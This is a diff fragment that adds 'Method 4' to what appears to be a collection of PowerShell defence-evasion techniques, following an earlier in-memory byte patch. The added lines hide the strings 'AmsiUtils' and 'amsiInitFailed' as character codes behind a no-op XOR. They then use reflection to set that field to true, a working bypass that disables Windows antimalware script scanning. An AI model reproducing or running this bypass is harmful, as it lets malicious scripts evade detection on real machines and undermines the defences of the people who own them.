@@ -152,3 +152,13 @@ $data = [Byte[]]@(0xC3, 0x90, 0x90, 0x90, 0x90)
 ==============================================
 
 Method 4:
+$charArray = @(83, 121, 115, 116, 101, 109, 46, 77, 97, 110, 97, 103, 101, 109, 101, 110, 116, 46, 65, 117, 116, 111, 109, 97, 116, 105, 111, 110, 46, 65, 109, 115, 105, 85, 116, 105, 108, 115)
+$typeName = -join ($charArray | ForEach-Object { [char]($_ -bxor 0) })  
+
+$fieldChars = @(97, 109, 115, 105, 73, 110, 105, 116, 70, 97, 105, 108, 101, 100)
+$fieldName = -join ($fieldChars | ForEach-Object { [char]($_ -bxor 0) })  
+
+$field = [Ref].Assembly.GetType($typeName).GetField($fieldName, 'NonPublic,Static')
+
+function Get-Bool { return !$false }
+$field.SetValue($null, (Get-Bool))
